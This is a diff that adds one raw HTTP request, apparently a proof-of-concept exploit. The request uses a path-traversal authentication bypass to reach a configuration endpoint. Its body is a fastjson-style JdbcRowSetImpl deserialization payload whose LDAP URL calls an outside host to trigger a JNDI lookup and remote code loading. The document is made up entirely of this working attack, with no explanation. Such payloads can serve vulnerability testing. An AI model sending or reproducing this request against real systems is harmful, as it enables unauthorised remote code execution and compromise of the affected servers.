@@ -1,0 +1,9 @@
+POST /trwfe/login.jsp/.%2e/rest/conf/editConfigVal HTTP/1.1
+Host: 
+Content-Type: application/json
+
+{
+    "@type": "com.sun.rowset.JdbcRowSetImpl",
+    "dataSourceName": "ldap://gobygo.net/A4",
+    "autoCommit": true
+}
